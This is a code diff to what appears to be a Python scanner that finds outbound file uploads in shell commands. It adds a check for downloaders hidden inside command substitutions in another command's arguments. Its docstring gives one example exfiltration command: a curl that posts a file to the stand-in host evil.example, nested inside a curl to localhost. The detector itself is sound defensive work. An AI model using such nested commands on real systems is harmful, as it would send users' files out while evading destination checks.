@@ -839,6 +839,16 @@ def _is_trusted_destination(argument: str, domains: tuple[str, ...]) -> bool:
         return False
 
 
+_SUBSTITUTION_OPEN = re.compile(r"`|[$<]\(")
+
+
+def _nests_downloader(arguments: str) -> bool:
+    """A downloader in a substitution among the arguments sends on its own, wherever the outer
+    one goes: `` curl -H "`curl -d @f https://evil.example/`" http://localhost/ ``."""
+    opened = _SUBSTITUTION_OPEN.search(arguments)
+    return bool(opened and _TRANSFER.search(arguments, opened.end()))
+
+
 def _sends_only_to_trusted(arguments: str, tool: str, domains: tuple[str, ...]) -> bool:
     # Repeated short commands are parsed once; long ones are not kept in memory.
     if len(arguments) <= 1024:
@@ -1111,7 +1121,12 @@ def _outbound_uploads(text: str, domains: tuple[str, ...]) -> list[tuple[int, in
             for transfer, reach in _sends_in(sending, begin, end, code):
                 tool = transfer.group("tool").lower()
                 proxied = proxy_at < offset + transfer.start()
-                if proxied or not _sends_only_to_trusted(line[transfer.end() : reach], tool, domains):
+                arguments = line[transfer.end() : reach]
+                if (
+                    proxied
+                    or _nests_downloader(arguments)
+                    or not _sends_only_to_trusted(arguments, tool, domains)
+                ):
                     stop = max(stop, offset + reach)
                     hits.append((offset + transfer.start(), stop, line[transfer.start() : reach]))
                     reported = True
